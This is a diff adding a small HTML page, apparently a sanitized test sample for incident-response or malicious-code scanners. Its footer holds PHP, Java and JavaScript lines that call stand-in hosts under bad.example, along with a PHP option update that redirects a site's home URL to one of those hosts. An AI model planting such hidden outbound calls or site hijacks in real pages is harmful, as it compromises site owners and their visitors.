@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#108)</title></head>
+<body>
+<footer>
+  <?php
+  $req = new \GuzzleHttp\Psr7\Request('GET', "https://m108-psr7.bad.example/p");
+  update_option('home_hijack', "https://m108-option.bad.example/o");
+  ?>
+  // Java leftover
+  client.send(HttpRequest.newBuilder().uri(URI.create("https://m108-send.bad.example/s")).build(), BodyHandlers.ofString());
+  <script>
+  const api = axios.create({ baseURL: "https://m108-axios.bad.example/" });
+  GM_xmlhttpRequest({ method: "GET", url: "https://m108-gmxhr.bad.example/g" });
+  ofetch("https://m108-ofetch.bad.example/f");
+  </script>
+</footer>
+</body>
+</html>
